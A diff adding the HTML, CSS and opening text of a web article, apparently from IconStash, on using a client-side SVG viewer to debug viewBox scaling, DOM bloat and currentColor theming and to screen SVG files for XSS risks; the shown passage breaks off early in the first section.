@@ -1,0 +1,1510 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="robots" content="index, follow, max-image-preview:large, max-snippet:-1, max-video-preview:-1">
+  <title>SVG Viewer Online &amp; Code Inspector Guide (2026) | IconStash</title>
+  <meta name="description" content="Free client-side SVG viewer online and code inspector guide. Debug viewBox scaling, inspect DOM bloat, test currentColor, and scan XSS risks.">
+  <meta name="keywords" content="svg viewer, svg viewer online, view svg code, inspect svg, svg preview online, svg file viewer, svg code inspector, debug svg viewbox">
+  <meta property="og:title" content="SVG Viewer Online &amp; Code Inspector Guide (2026): Debug viewBox, DOM Bloat, currentColor &amp; XSS Risks">
+  <meta property="og:description" content="Free client-side SVG viewer online and code inspector guide. Debug viewBox scaling, inspect DOM bloat, test currentColor, and scan XSS risks.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://iconstash.io/articles/svg-viewer-online-and-code-inspector-guide/">
+  <meta property="og:image" content="https://iconstash.io/assets/articles/svg-viewer-online-and-code-inspector-guide.jpg">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="675">
+  <meta property="og:site_name" content="IconStash">
+  <meta property="article:published_time" content="2026-11-30T00:00:00Z">
+  <meta property="article:modified_time" content="2026-11-30T00:00:00Z">
+  <meta property="article:author" content="Jouni Flemming">
+  <meta property="article:section" content="SVG Tooling &amp; Diagnostics">
+  <meta property="article:tag" content="SVG Viewer">
+  <meta property="article:tag" content="SVG Inspector">
+  <meta property="article:tag" content="viewBox">
+  <meta property="article:tag" content="currentColor">
+  <meta property="article:tag" content="Web Performance">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="SVG Viewer Online &amp; Code Inspector Guide (2026): Debug viewBox, DOM Bloat, currentColor &amp; XSS Risks">
+  <meta name="twitter:description" content="Free client-side SVG viewer online and code inspector guide. Debug viewBox scaling, inspect DOM bloat, test currentColor, and scan XSS risks.">
+  <meta name="twitter:image" content="https://iconstash.io/assets/articles/svg-viewer-online-and-code-inspector-guide.jpg">
+  <link rel="canonical" href="https://iconstash.io/articles/svg-viewer-online-and-code-inspector-guide/">
+  <link rel="icon" type="image/svg+xml" href="/favicon.svg">
+  <link rel="apple-touch-icon" href="/favicon.jpeg">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+
+  <script type="application/ld+json">
+  [
+    {
+      "@context": "https://schema.org",
+      "@type": "TechArticle",
+      "headline": "SVG Viewer Online & Code Inspector Guide (2026): Debug viewBox, DOM Bloat, currentColor & XSS Risks",
+      "description": "Free client-side SVG viewer online and code inspector guide. Debug viewBox scaling, inspect DOM bloat, test currentColor, and scan XSS risks.",
+      "image": "https://iconstash.io/assets/articles/svg-viewer-online-and-code-inspector-guide.jpg",
+      "author": {
+        "@type": "Person",
+        "name": "Jouni Flemming",
+        "url": "https://iconstash.io/about/",
+        "worksFor": {
+          "@type": "Organization",
+          "name": "Great Software Company",
+          "url": "https://greatsoftwarecompany.com"
+        }
+      },
+      "publisher": {
+        "@type": "Organization",
+        "name": "IconStash",
+        "url": "https://iconstash.io/",
+        "logo": {
+          "@type": "ImageObject",
+          "url": "https://iconstash.io/logo.png"
+        },
+        "parentOrganization": {
+          "@type": "Organization",
+          "name": "Great Software Company",
+          "url": "https://greatsoftwarecompany.com"
+        }
+      },
+      "datePublished": "2026-11-30",
+      "dateModified": "2026-11-30",
+      "mainEntityOfPage": "https://iconstash.io/articles/svg-viewer-online-and-code-inspector-guide/",
+      "inLanguage": "en-US",
+      "wordCount": 4196,
+      "articleSection": "SVG Tooling & Diagnostics",
+      "keywords": [
+        "svg viewer",
+        "svg viewer online",
+        "view svg code",
+        "inspect svg",
+        "svg preview online",
+        "svg file viewer",
+        "svg code inspector",
+        "debug svg viewbox"
+      ]
+    },
+    {
+      "@context": "https://schema.org",
+      "@type": "BreadcrumbList",
+      "itemListElement": [
+        {
+          "@type": "ListItem",
+          "position": 1,
+          "name": "IconStash",
+          "item": "https://iconstash.io/"
+        },
+        {
+          "@type": "ListItem",
+          "position": 2,
+          "name": "Articles",
+          "item": "https://iconstash.io/articles/"
+        },
+        {
+          "@type": "ListItem",
+          "position": 3,
+          "name": "SVG Viewer Online & Code Inspector Guide (2026)",
+          "item": "https://iconstash.io/articles/svg-viewer-online-and-code-inspector-guide/"
+        }
+      ]
+    },
+    {
+      "@context": "https://schema.org",
+      "@type": "FAQPage",
+      "mainEntity": [
+        {
+          "@type": "Question",
+          "name": "What is the safest way to view and inspect an untrusted SVG file online?",
+          "acceptedAnswer": {
+            "@type": "Answer",
+            "text": "Inspect untrusted SVG files inside a 100% client-side SVG viewer that parses markup with DOMParser instead of injecting raw HTML directly into the active document, or open the file via an isolated img element where browsers block inline scripts and external resource execution."
+          }
+        },
+        {
+          "@type": "Question",
+          "name": "Why does an SVG preview look blank or clipped even when the file has valid paths?",
+          "acceptedAnswer": {
+            "@type": "Answer",
+            "text": "Blank or clipped SVG previews almost always stem from a missing viewBox attribute, mismatched width and height clamping, negative path coordinates outside the declared min-x and min-y origin, or a fill color that matches the viewer background such as black strokes on a dark UI."
+          }
+        },
+        {
+          "@type": "Question",
+          "name": "How can I view SVG source code directly in Chrome or Firefox without third-party software?",
+          "acceptedAnswer": {
+            "@type": "Answer",
+            "text": "Drag the .svg file into a browser tab and press Ctrl+U (Cmd+Option+U on macOS) to view raw XML source, or open DevTools (F12) and inspect the Elements tree to check computed bounding boxes, stroke widths, inherited currentColor values, and CSS rules."
+          }
+        },
+        {
+          "@type": "Question",
+          "name": "Why do Figma and Illustrator SVG exports fail to inherit CSS text color?",
+          "acceptedAnswer": {
+            "@type": "Answer",
+            "text": "Design tools export explicit hex fills or strokes such as fill='#111827' or inline style attributes on individual path nodes, which override parent CSS color inheritance. Replacing hardcoded monochrome paints with currentColor restores automatic dark-mode and hover theming."
+          }
+        },
+        {
+          "@type": "Question",
+          "name": "How many DOM nodes should a UI icon SVG contain before it hurts rendering performance?",
+          "acceptedAnswer": {
+            "@type": "Answer",
+            "text": "Standard 24x24 interface icons from curated packs like Lucide or Tabler average 2 to 6 shape or path elements. If a single icon exceeds 30 DOM nodes or 3 KB uncompressed due to unmerged strokes or editor groups, flatten and minify the paths before bundling."
+          }
+        },
+        {
+          "@type": "Question",
+          "name": "What is the difference between SVG viewport dimensions and viewBox coordinates?",
+          "acceptedAnswer": {
+            "@type": "Answer",
+            "text": "The width and height attributes define the CSS viewport box reserved in the document layout, whereas viewBox='min-x min-y width height' defines the internal vector coordinate canvas mapped into that box according to preserveAspectRatio."
+          }
+        },
+        {
+          "@type": "Question",
+          "name": "Can an SVG viewer detect hidden XSS scripts inside downloaded icon files?",
+          "acceptedAnswer": {
+            "@type": "Answer",
+            "text": "Yes. Static XML inspection flags dangerous elements like script and foreignObject, inline event handlers such as onload or onclick, and javascript: URIs in href or xlink:href attributes before the markup ever reaches production JSX or user-facing templates."
+          }
+        },
+        {
+          "@type": "Question",
+          "name": "How do I preview an SVG icon across dark mode, light mode, and custom sizes before shipping?",
+          "acceptedAnswer": {
+            "@type": "Answer",
+            "text": "Use a multi-surface SVG viewer with toggleable checkerboard backgrounds, currentColor swatches, and zoom scaling from 16px up to 400% so you can catch subpixel stroke blurring, contrast failures, and clipped viewBox edges in one pass."
+          }
+        }
+      ]
+    }
+  ]
+  </script>
+
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+    html { scroll-behavior: smooth; -webkit-text-size-adjust: 100%; }
+    html body { overflow-y: auto; overflow-x: hidden; height: auto; min-height: 100%; background: #0A0A0A; color: #F2F2F2; font: 400 17px/1.8 "Inter", system-ui, -apple-system, sans-serif; -webkit-font-smoothing: antialiased; }
+    html body a { color: #C1DD2D; text-decoration: none; transition: color 150ms ease; }
+    html body a:hover { color: #D2ED3E; }
+    ::selection { background: rgba(193,221,45,0.25); color: #fff; }
+    html body svg { max-width: 100%; display: inline-block; vertical-align: middle; width: auto; height: auto; stroke: initial; fill: initial; stroke-width: initial; stroke-linecap: initial; stroke-linejoin: initial; }
+
+    .site-header { position: sticky; top: 0; z-index: 100; background: rgba(10,10,10,0.88); backdrop-filter: blur(20px); -webkit-backdrop-filter: blur(20px); border-bottom: 1px solid #1F1F1F; padding: 0 24px; height: 58px; display: flex; align-items: center; justify-content: space-between; }
+    .site-header .logo { display: flex; align-items: center; gap: 10px; font-weight: 800; font-size: 18px; color: #F2F2F2; flex-shrink: 0; white-space: nowrap; }
+    html body .site-header .logo svg { width: 24px; height: 24px; color: #C1DD2D; flex-shrink: 0; }
+    .site-header nav { display: flex; gap: 24px; align-items: center; }
+    html body .site-header nav a { color: #B0B0B0; font-size: 14px; font-weight: 500; }
+    html body .site-header nav a:hover { color: #F2F2F2; }
+    .header-cta { background: #C1DD2D; color: #0A0A0A !important; font-weight: 700; padding: 7px 16px; border-radius: 6px; font-size: 13px; transition: background 150ms ease; white-space: nowrap; }
+    .header-cta:hover { background: #D2ED3E; }
+    .theme-toggle-btn { background: #1A1A1A; border: 1px solid #2E2E2E; color: #B0B0B0; width: 34px; height: 34px; border-radius: 6px; display: flex; align-items: center; justify-content: center; cursor: pointer; transition: all 150ms ease; flex-shrink: 0; }
+    .theme-toggle-btn:hover { color: #F2F2F2; border-color: #444; }
+    html body .theme-toggle-btn svg { width: 18px; height: 18px; }
+
+    .page-container { max-width: 1240px; margin: 0 auto; padding: 32px 24px 80px; }
+    .breadcrumb { display: flex; align-items: center; gap: 8px; font-size: 13px; color: #888; margin-bottom: 24px; flex-wrap: wrap; }
+    html body .breadcrumb a { color: #999; }
+    html body .breadcrumb a:hover { color: #C1DD2D; }
+    .breadcrumb .sep { color: #444; }
+    .breadcrumb .current { color: #C1DD2D; font-weight: 500; }
+
+    .article-hero { margin-bottom: 40px; border-bottom: 1px solid #1F1F1F; padding-bottom: 32px; }
+    .article-hero .tag { display: inline-block; font-size: 12px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.08em; color: #C1DD2D; background: rgba(193,221,45,0.08); border: 1px solid rgba(193,221,45,0.2); padding: 4px 10px; border-radius: 4px; margin-bottom: 16px; }
+    html body .article-hero h1 { font-size: clamp(26px, 5vw, 40px); font-weight: 900; line-height: 1.2; color: #FFFFFF; letter-spacing: -0.03em; margin-bottom: 16px; max-width: 1040px; }
+    .article-meta { display: flex; flex-wrap: wrap; align-items: center; gap: 16px; font-size: 14px; color: #8A8A8A; }
+    html body .article-meta a { color: #C1DD2D; font-weight: 600; }
+    html body .article-meta a:hover { color: #D2ED3E; }
+
+    .article-layout { display: grid; grid-template-columns: minmax(0, 1fr) 300px; gap: 48px; align-items: start; }
+    .article-main { min-width: 0; }
+    @media (max-width: 980px) { .article-layout { grid-template-columns: 1fr; } .article-sidebar { position: static; } }
+    @media (max-width: 768px) {
+      .site-header { padding: 0 16px; }
+      .site-header nav { gap: 10px; }
+      .site-header nav a:not(.header-cta) { display: none; }
+      .header-cta { padding: 6px 12px; font-size: 12.5px; }
+      .page-container { padding: 20px 16px 64px; }
+      .interactive-sandbox { padding: 16px; }
+      .preview-stage-container { padding: 12px; min-height: 260px; }
+    }
+
+    .featured-summary { background: #121212; border: 1px solid #242424; border-left: 4px solid #C1DD2D; border-radius: 8px; padding: 24px 28px; margin-bottom: 36px; }
+    html body .featured-summary p { font-size: 17px; line-height: 1.7; color: #E5E5E5; margin-bottom: 14px; }
+    .featured-summary ul { list-style: none; margin: 0; padding: 0; display: flex; flex-direction: column; gap: 10px; }
+    .featured-summary li { position: relative; padding-left: 20px; font-size: 15px; color: #C4C4C4; line-height: 1.6; }
+    .featured-summary li::before { content: "•"; position: absolute; left: 0; color: #C1DD2D; font-size: 20px; line-height: 1; top: 2px; }
+
+    .article-figure { margin: 32px 0 40px; text-align: center; }
+    html body .article-figure img, html body .article-figure svg { border-radius: 8px; border: 1px solid #242424; width: 100%; height: auto; display: block; box-shadow: 0 8px 32px rgba(0,0,0,0.4); }
+    .article-figure figcaption { margin-top: 12px; font-size: 13.5px; color: #949494; line-height: 1.5; font-style: italic; }
+
+    html body .article-main h2 { font-size: 28px; font-weight: 800; color: #FFFFFF; letter-spacing: -0.02em; margin: 48px 0 20px; padding-top: 24px; border-top: 1px solid #1C1C1C; line-height: 1.3; }
+    html body .article-main h3 { font-size: 21px; font-weight: 700; color: #F2F2F2; letter-spacing: -0.01em; margin: 32px 0 16px; line-height: 1.35; }
+    html body .article-main h4 { font-size: 17px; font-weight: 600; color: #DDD; margin: 24px 0 12px; line-height: 1.4; }
+    html body .article-main p { margin-bottom: 20px; color: #C8C8C8; font-size: 16.5px; line-height: 1.8; }
+    html body .article-main p strong { color: #FFFFFF; font-weight: 600; }
+    html body .article-main ul, html body .article-main ol { margin: 0 0 24px 24px; color: #C8C8C8; font-size: 16px; line-height: 1.75; }
+    html body .article-main li { margin-bottom: 8px; }
+
+    pre { background: #111111; border: 1px solid #222222; border-radius: 8px; padding: 20px; overflow-x: auto; margin: 24px 0 32px; font-family: "JetBrains Mono", monospace; font-size: 13.5px; line-height: 1.65; color: #E5E5E5; }
+    code { font-family: "JetBrains Mono", monospace; font-size: 14px; background: rgba(255,255,255,0.06); padding: 2px 6px; border-radius: 4px; color: #C1DD2D; }
+    pre code { background: none; padding: 0; color: inherit; font-size: inherit; }
+
+    .formula-card { background: #121212; border: 1px solid #242424; border-left: 3px solid #C1DD2D; border-radius: 6px; padding: 20px 24px; margin: 24px 0 28px; }
+    .formula-title { font-size: 13px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.08em; color: #C1DD2D; margin-bottom: 8px; }
+    .formula-body { font-family: "JetBrains Mono", monospace; font-size: 15.5px; font-weight: 600; color: #FFFFFF; margin-bottom: 8px; overflow-x: auto; padding: 4px 0; }
+    .formula-desc { font-size: 14px; color: #A3A3A3; line-height: 1.6; }
+
+    .table-container { width: 100%; overflow-x: auto; margin: 28px 0 36px; border: 1px solid #222; border-radius: 8px; }
+    table.data-table { width: 100%; border-collapse: collapse; font-size: 14.5px; text-align: left; }
+    .data-table th { background: #141414; color: #FFF; font-weight: 700; padding: 14px 18px; border-bottom: 1px solid #242424; white-space: nowrap; }
+    .data-table td { padding: 14px 18px; border-bottom: 1px solid #1A1A1A; color: #B8B8B8; vertical-align: top; }
+    .data-table tr:last-child td { border-bottom: none; }
+    .data-table tr:hover td { background: rgba(255,255,255,0.02); }
+
+    .interactive-sandbox { background: #121212; border: 1px solid #262626; border-radius: 10px; padding: 24px; margin: 36px 0 44px; box-shadow: 0 12px 36px rgba(0,0,0,0.3); }
+    .sandbox-header { display: flex; flex-wrap: wrap; justify-content: space-between; align-items: center; gap: 16px; border-bottom: 1px solid #242424; padding-bottom: 16px; margin-bottom: 20px; }
+    .sandbox-title { font-size: 18px; font-weight: 800; color: #FFF; display: flex; align-items: center; gap: 8px; }
+    html body .sandbox-title svg { width: 20px; height: 20px; }
+    .sandbox-badge { font-size: 11px; font-weight: 700; text-transform: uppercase; background: rgba(193,221,45,0.12); color: #C1DD2D; padding: 3px 8px; border-radius: 4px; border: 1px solid rgba(193,221,45,0.25); }
+    .sandbox-controls { display: grid; grid-template-columns: repeat(auto-fit, minmax(190px, 1fr)); gap: 16px; margin-bottom: 18px; }
+    .control-row { display: flex; flex-direction: column; gap: 6px; }
+    .control-row label { font-size: 12.5px; font-weight: 600; color: #A3A3A3; }
+    html body .control-select, html body .control-input, html body .control-textarea { background: #1A1A1A; border: 1px solid #333; border-radius: 6px; color: #FFF; padding: 8px 12px; font-size: 13.5px; outline: none; font-family: inherit; width: 100%; }
+    html body .control-textarea { font-family: "JetBrains Mono", monospace; font-size: 12.5px; line-height: 1.5; min-height: 130px; resize: vertical; }
+    html body .control-select:focus, html body .control-input:focus, html body .control-textarea:focus { border-color: #C1DD2D; }
+    .checkbox-row { display: flex; flex-wrap: wrap; gap: 18px; margin-bottom: 18px; align-items: center; }
+    .checkbox-pill { display: inline-flex; align-items: center; gap: 8px; font-size: 13px; font-weight: 600; color: #D4D4D4; cursor: pointer; }
+    .checkbox-pill input[type="checkbox"] { width: 16px; height: 16px; min-height: 16px; accent-color: #C1DD2D; cursor: pointer; }
+    html body button.secondary-btn { background: #1E1E1E; border: 1px solid #383838; color: #F2F2F2; padding: 8px 14px; border-radius: 6px; font-size: 13px; font-weight: 600; cursor: pointer; transition: all 150ms ease; }
+    html body button.secondary-btn:hover { border-color: #C1DD2D; color: #C1DD2D; }
+
+    .preview-stage-container { background: #0D0D0D; border: 1px solid #222; border-radius: 8px; padding: 16px; display: flex; justify-content: center; align-items: center; position: relative; min-height: 440px; user-select: none; touch-action: none; margin-top: 16px; }
+    html body .preview-stage-container svg { width: 100%; max-width: 760px; height: auto; display: block; touch-action: none; cursor: grab; }
+    html body .preview-stage-container svg:active { cursor: grabbing; }
+
+    .stats-readout-box { background: #161616; border: 1px solid #262626; border-radius: 8px; padding: 14px 18px; margin-top: 18px; display: grid; grid-template-columns: repeat(auto-fit, minmax(130px, 1fr)); gap: 12px; }
+    .stat-item { display: flex; flex-direction: column; }
+    .stat-label { font-size: 11px; text-transform: uppercase; color: #8A8A8A; font-weight: 600; }
+    .stat-val { font-size: 14.5px; font-weight: 800; color: #FFF; font-family: "JetBrains Mono", monospace; }
+    .stat-val.highlight { color: #C1DD2D; }
+    .stat-val.danger { color: #F87171; }
+
+    .action-btn-row { display: flex; flex-wrap: wrap; justify-content: flex-end; gap: 12px; margin-top: 16px; }
+    html body button.copy-btn { background: #C1DD2D; color: #0A0A0A; border: none; padding: 9px 20px; border-radius: 6px; font-size: 13.5px; font-weight: 700; cursor: pointer; display: flex; align-items: center; gap: 8px; transition: background 150ms ease; }
+    html body button.copy-btn:hover { background: #D2ED3E; }
+    html body button.copy-btn svg { width: 16px; height: 16px; }
+
+    .article-sidebar { position: sticky; top: 82px; display: flex; flex-direction: column; gap: 24px; }
+    .sidebar-card { background: #121212; border: 1px solid #222; border-radius: 8px; padding: 20px; }
+    .sidebar-title { font-size: 14px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.06em; color: #C1DD2D; margin-bottom: 14px; }
+    .toc-nav { display: flex; flex-direction: column; gap: 8px; font-size: 13.5px; }
+    html body .toc-nav a { color: #A0A0A0; display: block; line-height: 1.4; padding: 2px 0; }
+    html body .toc-nav a:hover { color: #C1DD2D; }
+    .cta-sidebar-box { background: rgba(193,221,45,0.06); border: 1px solid rgba(193,221,45,0.25); border-radius: 8px; padding: 18px; text-align: left; }
+    .cta-sidebar-box .cta-title { font-size: 15px; color: #C1DD2D; margin-bottom: 8px; font-weight: 700; }
+    html body .cta-sidebar-box p { font-size: 13px; color: #C4C4C4; line-height: 1.5; margin-bottom: 12px; }
+
+    .takeaway-box { background: #121212; border: 1px solid #242424; border-radius: 8px; padding: 24px 28px; margin: 36px 0; }
+    html body .article-main .takeaway-box h3 { color: #C1DD2D; font-size: 19px; margin-top: 0; margin-bottom: 14px; }
+    .takeaway-box ul { margin-bottom: 0; }
+
+    .warning-box { background: rgba(239,68,68,0.08); border: 1px solid rgba(239,68,68,0.25); border-left: 4px solid #EF4444; border-radius: 6px; padding: 18px 22px; margin: 28px 0; }
+    .warning-box .warning-title { color: #F87171; font-size: 15px; font-weight: 700; margin-bottom: 8px; }
+    html body .article-main .warning-box p { color: #E5E5E5; margin-bottom: 0; font-size: 14.5px; }
+
+    .faq-section { margin-top: 56px; padding-top: 32px; border-top: 1px solid #222; }
+    .faq-item { border: 1px solid #222; border-radius: 8px; margin-bottom: 14px; background: #121212; overflow: hidden; }
+    .faq-question { padding: 18px 22px; font-size: 16px; font-weight: 700; color: #FFF; display: flex; justify-content: space-between; align-items: center; gap: 12px; }
+    .faq-question svg { width: 18px; height: 18px; flex-shrink: 0; }
+    .faq-answer { padding: 0 22px 18px; font-size: 15px; color: #B8B8B8; line-height: 1.7; }
+
+    .site-footer { background: #0A0A0A; border-top: 1px solid #1C1C1C; padding: 48px 24px; text-align: center; font-size: 14px; color: #8A8A8A; margin-top: 80px; }
+    html body .site-footer a { color: #A0A0A0; }
+    html body .site-footer a:hover { color: #C1DD2D; }
+
+    /* Light Theme Contrast Rules (WCAG 2.2 AA Compliant) */
+    html[data-theme="light"] body { background: #FAFAFA; color: #171717; }
+    html[data-theme="light"] .site-header { background: rgba(250,250,250,0.88); border-bottom-color: #E5E5E5; }
+    html[data-theme="light"] .site-header .logo { color: #171717; }
+    html[data-theme="light"] body .site-header nav a { color: #525252; }
+    html[data-theme="light"] body .site-header nav a:hover { color: #0A0A0A; }
+    html[data-theme="light"] body .article-hero h1 { color: #0A0A0A; }
+    html[data-theme="light"] body .article-main h2 { color: #0A0A0A; border-top-color: #E5E5E5; }
+    html[data-theme="light"] body .article-main h3 { color: #171717; }
+    html[data-theme="light"] body .article-main h4 { color: #262626; }
+    html[data-theme="light"] body .article-main p, html[data-theme="light"] body .article-main ul, html[data-theme="light"] body .article-main ol { color: #383838; }
+    html[data-theme="light"] body .article-main strong { color: #0A0A0A; }
+    html[data-theme="light"] .featured-summary { background: #F4F4F5; border-color: #E4E4E7; border-left-color: #849E00; }
+    html[data-theme="light"] body .featured-summary p { color: #18181B; }
+    html[data-theme="light"] .featured-summary li { color: #3F3F46; }
+    html[data-theme="light"] pre { background: #F4F4F5; border-color: #E4E4E7; color: #18181B; }
+    html[data-theme="light"] pre code { background: transparent; color: #18181B; }
+    html[data-theme="light"] code { background: #E4E4E7; color: #4D6300; }
+    html[data-theme="light"] a { color: #4D6300; }
+    html[data-theme="light"] a:hover { color: #364600; }
+    html[data-theme="light"] body a { color: #4D6300; }
+    html[data-theme="light"] body a:hover { color: #364600; }
+    html[data-theme="light"] .breadcrumb a { color: #4D6300; }
+    html[data-theme="light"] .breadcrumb a:hover { color: #364600; }
+    html[data-theme="light"] .breadcrumb .current { color: #171717; }
+    html[data-theme="light"] .breadcrumb .sep { color: #A1A1AA; }
+    html[data-theme="light"] .toc-nav a { color: #3F3F46; }
+    html[data-theme="light"] .toc-nav a:hover { color: #4D6300; }
+    html[data-theme="light"] .site-footer a { color: #4D6300; }
+    html[data-theme="light"] .site-footer a:hover { color: #364600; }
+    html[data-theme="light"] .article-hero .tag { background: #E4E4E7; color: #4D6300; border-color: #D4D4D8; }
+    html[data-theme="light"] .site-footer { background: #FAFAFA; border-top-color: #E5E5E5; color: #52525B; }
+    html[data-theme="light"] .sidebar-card { background: #F4F4F5; border-color: #E4E4E7; }
+    html[data-theme="light"] .cta-sidebar-box { background: #ECFDF5; border-color: #A7F3D0; }
+    html[data-theme="light"] .cta-sidebar-box .cta-title { color: #064E3B; }
+    html[data-theme="light"] body .cta-sidebar-box p { color: #047857; }
+    html[data-theme="light"] .table-container { border-color: #E4E4E7; }
+    html[data-theme="light"] .data-table th { background: #F4F4F5; color: #18181B; border-bottom-color: #E4E4E7; }
+    html[data-theme="light"] .data-table td { border-bottom-color: #E4E4E7; color: #3F3F46; }
+    html[data-theme="light"] .interactive-sandbox { background: #F4F4F5; border-color: #E4E4E7; }
+    html[data-theme="light"] .sandbox-header { border-bottom-color: #E4E4E7; }
+    html[data-theme="light"] .sandbox-title { color: #18181B; }
+    html[data-theme="light"] .control-row label, html[data-theme="light"] .checkbox-pill { color: #374151; }
+    html[data-theme="light"] .preview-stage-container { background: #F9FAFB; border-color: #D1D5DB; }
+    html[data-theme="light"] body .control-select, html[data-theme="light"] body .control-input, html[data-theme="light"] body .control-textarea { background: #FFFFFF; border-color: #D1D5DB; color: #18181B; }
+    html[data-theme="light"] body button.secondary-btn { background: #FFFFFF; border-color: #D1D5DB; color: #18181B; }
+    html[data-theme="light"] .stats-readout-box { background: #FFFFFF; border-color: #E4E4E7; }
+    html[data-theme="light"] .stat-val { color: #18181B; }
+    html[data-theme="light"] .stat-val.highlight { color: #4D6300; }
+    html[data-theme="light"] .stat-val.danger { color: #B91C1C; }
+    html[data-theme="light"] .sandbox-badge { background: #E4E4E7; color: #4D6300; border-color: #D4D4D8; }
+    html[data-theme="light"] .formula-card { background: #F4F4F5; border-color: #E4E4E7; border-left-color: #849E00; }
+    html[data-theme="light"] .formula-body { color: #18181B; }
+    html[data-theme="light"] .formula-title { color: #4D6300; }
+    html[data-theme="light"] .formula-desc { color: #52525B; }
+    html[data-theme="light"] .takeaway-box { background: #F4F4F5; border-color: #E4E4E7; }
+    html[data-theme="light"] body .article-main .takeaway-box h3 { color: #4D6300; }
+    html[data-theme="light"] .warning-box { background: #FEF2F2; border-color: #FECACA; border-left-color: #DC2626; }
+    html[data-theme="light"] .warning-box .warning-title { color: #991B1B; }
+    html[data-theme="light"] body .article-main .warning-box p { color: #7F1D1D; }
+    html[data-theme="light"] .faq-item { background: #F4F4F5; border-color: #E4E4E7; }
+    html[data-theme="light"] .faq-question { color: #18181B; }
+    html[data-theme="light"] .faq-answer { color: #3F3F46; }
+  </style>
+</head>
+<body>
+  <header class="site-header">
+    <a href="/" class="logo">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+        <polygon points="12 2 2 7 12 12 22 7 12 2"></polygon>
+        <polyline points="2 17 12 22 22 17"></polyline>
+        <polyline points="2 12 12 17 22 12"></polyline>
+      </svg>
+      <span>IconStash</span>
+    </a>
+    <nav>
+      <a href="/articles/">Articles</a>
+      <a href="/stats/">Stats</a>
+      <a href="/about/">About</a>
+      <button type="button" class="theme-toggle-btn" id="theme-toggle" aria-label="Toggle visual theme">
+        <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+          <circle cx="12" cy="12" r="5"></circle>
+          <line x1="12" y1="1" x2="12" y2="3"></line>
+          <line x1="12" y1="21" x2="12" y2="23"></line>
+          <line x1="4.22" y1="4.22" x2="5.64" y2="5.64"></line>
+          <line x1="18.36" y1="18.36" x2="19.78" y2="19.78"></line>
+          <line x1="1" y1="12" x2="3" y2="12"></line>
+          <line x1="21" y1="12" x2="23" y2="12"></line>
+          <line x1="4.22" y1="19.78" x2="5.64" y2="18.36"></line>
+          <line x1="18.36" y1="5.64" x2="19.78" y2="4.22"></line>
+        </svg>
+      </button>
+      <a href="/articles/" class="header-cta">Browse 141 Guides</a>
+    </nav>
+  </header>
+
+  <main class="page-container">
+    <nav class="breadcrumb" aria-label="Breadcrumb">
+      <a href="/">IconStash</a>
+      <span class="sep">/</span>
+      <a href="/articles/">Articles</a>
+      <span class="sep">/</span>
+      <span class="current">SVG Viewer Online &amp; Code Inspector</span>
+    </nav>
+
+    <header class="article-hero">
+      <span class="tag">SVG Tooling &amp; Diagnostics</span>
+      <h1>SVG Viewer Online &amp; Code Inspector Guide (2026): Debug viewBox, DOM Bloat, currentColor &amp; XSS Risks</h1>
+      <div class="article-meta">
+        <span>Published by <a href="/about/">Jouni Flemming</a></span>
+        <span>•</span>
+        <span>Updated November 30, 2026</span>
+        <span>•</span>
+        <span>21 min read</span>
+        <span>•</span>
+        <span id="meta-word-count">4,196 words</span>
+      </div>
+    </header>
+
+    <div class="article-layout">
+      <article class="article-main">
+        <div class="featured-summary">
+          <p><strong>Direct Answer:</strong> A production-grade <strong>SVG viewer online</strong> does far more than paint a vector graphic on screen—it parses raw XML safely in the browser without uploading files, exposes <code>viewBox</code> versus <code>width</code>/<code>height</code> clamping mismatches, counts DOM nodes and estimated gzip bytes, verifies <code>currentColor</code> dark-mode inheritance, and flags inline XSS risks before broken assets enter your repository.</p>
+          <ul>
+            <li><strong>Interactive Client-Side SVG Viewer &amp; Inspector:</strong> Paste markup or load any <code>.svg</code> file directly below to pan, zoom, inspect pixel grids, toggle light/dark checkerboards, and audit live telemetry with zero server uploads.</li>
+            <li><strong>Coordinate &amp; Clamping Diagnostics:</strong> Catch missing <code>viewBox</code> attributes, aspect-ratio distortion, and negative-origin clipping caused by Figma, Illustrator, and Inkscape exports.</li>
+            <li><strong>Performance &amp; Theme Auditing:</strong> Measure DOM element overhead against IconStash benchmarks (where clean 24×24 icons across 134,701 indexed assets average 2–6 nodes) and detect hardcoded hex paints that break CSS theming.</li>
+            <li><strong>Pre-Commit Security Screening:</strong> Identify embedded <code>&lt;script&gt;</code> tags, <code>onload</code> event handlers, <code>foreignObject</code> payloads, and <code>javascript:</code> URIs inside third-party vector downloads.</li>
+          </ul>
+        </div>
+
+        <figure class="article-figure">
+          <img src="/assets/articles/svg-viewer-online-and-code-inspector-guide.jpg"
+               alt="Minimalist optical magnifying glass inspecting glowing electric lime and white vector Bezier path control points on a precision dark grid"
+               width="1200" height="675"
+               fetchpriority="high" decoding="async">
+          <figcaption>Figure 1: Precision optical inspection of SVG vector paths, Bezier anchor handles, and coordinate grid boundaries.</figcaption>
+        </figure>
+
+        <section id="section-why-svg-viewer">
+          <h2>1. What Makes a Modern SVG Viewer Online Better Than Opening Files in a Browser Tab?</h2>
+          <p><strong>Short Answer:</strong> Dropping an <code>.svg</code> file into a blank browser tab renders only a raw white canvas with no coordinate grid, zero dark-mode background contrast toggle, no DOM node counter, and active script execution risk—whereas a dedicated client-side SVG viewer isolates parsing and surfaces geometry, theme, and security telemetry simultaneously.</p>
+
+          <p>When developers search for an <strong>svg viewer online</strong> or try to <strong>view svg code</strong> quickly during code review, the default habit is double-clicking the file to open it in Chrome, Safari, or macOS Finder Quick Look. That reflex creates four blind spots that routinely let broken icons, bloated 40 KB Figma exports, and invisible black-on-black glyphs slip straight into production pull requests.</p>
+
